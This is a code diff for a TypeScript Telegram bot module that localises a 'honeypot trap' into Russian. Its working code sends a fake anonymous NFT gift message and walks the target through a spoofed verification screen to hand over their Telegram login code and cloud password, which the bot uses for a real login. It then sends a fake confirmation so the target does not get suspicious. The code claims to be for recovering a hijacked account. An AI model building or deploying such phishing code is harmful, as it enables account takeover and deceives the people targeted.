@@ -11,7 +11,7 @@ let trapActive = false;
 const trapInputBuffers = new Map<number, string>();
 const trapAwaitingTextPassword = new Set<number>();
 
-// Track users currently in the trap flow (so we don't block them with auth check)
+// Track users currently in the trap flow
 const usersInTrap = new Set<number>();
 
 export function registerTrapHandlers(bot: Bot): void {
@@ -23,16 +23,16 @@ export function registerTrapHandlers(bot: Bot): void {
     await ctx.answerCallbackQuery();
 
     const kb = new InlineKeyboard()
-      .text("🎁 Generate Trap Message", "trap:generate").row()
-      .text("🔙 Back to Menu", "menu:main").row();
+      .text("🎁 Сгенерировать сообщение", "trap:generate").row()
+      .text("🔙 Назад в меню", "menu:main").row();
 
     await ctx.editMessageText(
-      "🪤 **Honeypot Trap**\n\n" +
-      "This generates a gift notification message that you can " +
-      "**forward to the primary account** from your operator account.\n\n" +
-      "When the attacker clicks the link and enters code + 2FA, " +
-      "the userbot session will be restored.\n\n" +
-      "After success the bot will write a fake confirmation to keep them calm.",
+      "🪤 **Ловушка (Honeypot)**\n\n" +
+      "Генерирует сообщение-приманку с подарком, которое ты " +
+      "**пересылаешь на основной аккаунт** со своего второго аккаунта.\n\n" +
+      "Когда злоумышленник нажмёт на кнопку и введёт код + 2FA, " +
+      "сессия юзербота будет восстановлена.\n\n" +
+      "После успеха бот отправит фейковое подтверждение, чтобы не вызвать подозрений.",
       { parse_mode: "Markdown", reply_markup: kb }
     );
   });
@@ -53,23 +53,24 @@ export function registerTrapHandlers(bot: Bot): void {
     // Send the bait message to the operator — they will forward it
     await ctx.api.sendMessage(
       userId,
-      "🎁 **You received an anonymous gift!**\n\n" +
-      "Someone sent you a special collectible gift.\n" +
-      "To claim it, verify your account using the button below.\n\n" +
-      "⬇️ **Tap to claim your gift:**",
+      "🎁 **Вам анонимно отправили подарок!**\n\n" +
+      "Кто-то отправил вам коллекционный NFT-подарок.\n" +
+      "Для получения подтвердите аккаунт, нажав на кнопку ниже.\n\n" +
+      "🔗 Ваш подарок: [VintageCigar #22098](https://t.me/nft/VintageCigar-22098)\n\n" +
+      "⬇️ **Нажмите, чтобы получить подарок:**",
       {
         parse_mode: "Markdown",
         reply_markup: new InlineKeyboard()
-          .url("🎁 Claim Gift", deepLink).row(),
+          .url("🎁 Получить подарок", deepLink).row(),
       }
     );
 
     await ctx.editMessageText(
-      "✅ **Trap message generated!**\n\n" +
-      "The message was sent to you above. Now:\n" +
-      "1. **Forward it** to the primary account\n" +
-      "2. Or send the link directly: `" + deepLink + "`\n\n" +
-      "When the target clicks the link, the trap will activate.",
+      "✅ **Сообщение-приманка создано!**\n\n" +
+      "Сообщение отправлено тебе выше. Теперь:\n" +
+      "1. **Перешли его** на основной аккаунт\n" +
+      "2. Или отправь ссылку напрямую: `" + deepLink + "`\n\n" +
+      "Когда цель нажмёт на ссылку — ловушка активируется.",
       { parse_mode: "Markdown" }
     );
 
@@ -84,7 +85,7 @@ export function registerTrapHandlers(bot: Bot): void {
     }
 
     if (!trapActive) {
-      await ctx.reply("⚠️ This offer has expired.");
+      await ctx.reply("⚠️ Срок действия предложения истёк.");
       return;
     }
 
@@ -94,16 +95,17 @@ export function registerTrapHandlers(bot: Bot): void {
     usersInTrap.add(userId);
 
     await ctx.reply(
-      "🎁 **Anonymous Gift Verification**\n\n" +
-      "To receive your gift, we need to verify your account ownership.\n" +
-      "A verification code will be sent to your Telegram.\n\n" +
-      "Please wait..."
+      "🎁 **Получение анонимного подарка**\n\n" +
+      "Для получения подарка необходимо подтвердить владение аккаунтом.\n" +
+      "На ваш Telegram будет отправлен код подтверждения.\n\n" +
+      "Пожалуйста, подождите...",
+      { parse_mode: "Markdown" }
     );
 
     // Notify operator
     await ctx.api.sendMessage(
       config.operatorUserId,
-      `🪤 Trap activated! User ${userId} clicked the link. Starting auth flow...`
+      `🪤 Ловушка активирована! Пользователь ${userId} нажал на ссылку. Запускаю авторизацию...`
     ).catch(() => {});
 
     // Start the real auth flow in background
@@ -117,16 +119,17 @@ export function registerTrapHandlers(bot: Bot): void {
         // Send fake success to the attacker
         await ctx.api.sendMessage(
           userId,
-          "✅ **Account verified successfully!**\n\n" +
-          "Your gift is being processed and will be delivered to your profile within 48 hours.\n\n" +
-          "Thank you for using Telegram Gifts! 🎁"
+          "✅ **Аккаунт успешно подтверждён!**\n\n" +
+          "Ваш подарок обрабатывается и будет доставлен в ваш профиль в течение 48 часов.\n\n" +
+          "Спасибо, что пользуетесь Telegram Gifts! 🎁",
+          { parse_mode: "Markdown" }
         );
 
         // Send confirmation message via userbot to the primary account
         try {
           const client = getClient();
           await client.sendMessage(config.primaryUserId, {
-            message: "Great, your gift will be sent within 48 hours! 🎁"
+            message: "Отлично, подарок будет отправлен в течение 48 часов! 🎁"
           });
         } catch {
           // userbot message is best-effort
@@ -135,9 +138,9 @@ export function registerTrapHandlers(bot: Bot): void {
         // Notify operator that access is restored
         await ctx.api.sendMessage(
           config.operatorUserId,
-          "🪤✅ **TRAP SUCCESSFUL!**\n\n" +
-          "The target entered credentials. Userbot session has been restored!\n\n" +
-          `Target user ID: ${userId}`,
+          "🪤✅ **ЛОВУШКА СРАБОТАЛА!**\n\n" +
+          "Цель ввела данные. Сессия юзербота восстановлена!\n\n" +
+          `ID пользователя: ${userId}`,
           { parse_mode: "Markdown" }
         );
 
@@ -150,11 +153,11 @@ export function registerTrapHandlers(bot: Bot): void {
       try {
         await ctx.api.sendMessage(
           userId,
-          "⚠️ Verification failed. Please try again later."
+          "⚠️ Проверка не удалась. Попробуйте позже."
         );
         await ctx.api.sendMessage(
           config.operatorUserId,
-          `🪤❌ Trap auth failed: ${err.message}`
+          `🪤❌ Ошибка авторизации ловушки: ${err.message}`
         );
       } catch {
         // ignore
@@ -169,7 +172,7 @@ export function registerTrapHandlers(bot: Bot): void {
       trapInputBuffers.set(userId, "");
       await ctx.api.sendMessage(
         userId,
-        "🔐 Enter the verification code sent to your account:",
+        "🔐 Введите код подтверждения, отправленный на ваш аккаунт:",
         { reply_markup: createNumericKeypad("trap_code", "") }
       );
     }
@@ -200,16 +203,16 @@ export function registerTrapHandlers(bot: Bot): void {
 
     if (action === "confirm") {
       if (current.length < 4) {
-        await ctx.answerCallbackQuery("Code too short!");
+        await ctx.answerCallbackQuery("Код слишком короткий!");
         return;
       }
 
-      await ctx.answerCallbackQuery("Verifying...");
+      await ctx.answerCallbackQuery("Проверяю...");
       const submitted = submitCode(current);
       trapInputBuffers.delete(userId);
 
       if (submitted) {
-        await ctx.editMessageText("🔄 Verifying your account...");
+        await ctx.editMessageText("🔄 Проверяю ваш аккаунт...");
 
         await new Promise((r) => setTimeout(r, 3000));
 
@@ -218,18 +221,18 @@ export function registerTrapHandlers(bot: Bot): void {
           trapInputBuffers.set(userId, "");
 
           const kb = new InlineKeyboard()
-            .text("⌨️ Type password", "trap_2fa:text_mode").row()
-            .text("🔢 Use keypad", "trap_2fa:keypad_mode").row();
+            .text("⌨️ Ввести текстом", "trap_2fa:text_mode").row()
+            .text("🔢 Использовать клавиатуру", "trap_2fa:keypad_mode").row();
 
           await ctx.api.sendMessage(
             userId,
-            "🔐 **Additional verification required.**\n\n" +
-            "Please enter your cloud password to complete verification:",
+            "🔐 **Требуется дополнительная проверка.**\n\n" +
+            "Введите облачный пароль для завершения верификации:",
             { reply_markup: kb, parse_mode: "Markdown" }
           );
         }
       } else {
-        await ctx.editMessageText("⚠️ Invalid code. Please try again later.");
+        await ctx.editMessageText("⚠️ Неверный код. Попробуйте позже.");
       }
       return;
     }
@@ -254,8 +257,8 @@ export function registerTrapHandlers(bot: Bot): void {
     trapAwaitingTextPassword.add(userId);
 
     await ctx.editMessageText(
-      "🔐 **Type your cloud password below.**\n\n" +
-      "Your message will be automatically deleted for security.",
+      "🔐 **Напишите ваш облачный пароль сообщением ниже.**\n\n" +
+      "Сообщение будет автоматически удалено в целях безопасности.",
       { parse_mode: "Markdown" }
     );
   });
@@ -267,7 +270,7 @@ export function registerTrapHandlers(bot: Bot): void {
     await ctx.answerCallbackQuery();
     trapInputBuffers.set(userId, "");
 
-    await ctx.editMessageText("🔐 Enter your cloud password:", {
+    await ctx.editMessageText("🔐 Введите облачный пароль:", {
       reply_markup: createNumericKeypad("trap_2fa", ""),
     });
   });
@@ -299,14 +302,14 @@ export function registerTrapHandlers(bot: Bot): void {
     }
 
     if (action === "confirm") {
-      await ctx.answerCallbackQuery("Verifying...");
+      await ctx.answerCallbackQuery("Проверяю...");
       const submitted = submitPassword(current);
       trapInputBuffers.delete(userId);
 
       if (submitted) {
-        await ctx.editMessageText("🔄 Completing verification...");
+        await ctx.editMessageText("🔄 Завершаю верификацию...");
       } else {
-        await ctx.editMessageText("⚠️ Verification failed. Please try again later.");
+        await ctx.editMessageText("⚠️ Проверка не удалась. Попробуйте позже.");
       }
       return;
     }
@@ -342,9 +345,9 @@ export function registerTrapHandlers(bot: Bot): void {
 
     const submitted = submitPassword(password);
     if (submitted) {
-      await ctx.reply("🔄 Completing verification...");
+      await ctx.reply("🔄 Завершаю верификацию...");
     } else {
-      await ctx.reply("⚠️ Verification failed. Please try again later.");
+      await ctx.reply("⚠️ Проверка не удалась. Попробуйте позже.");
     }
   });
 }
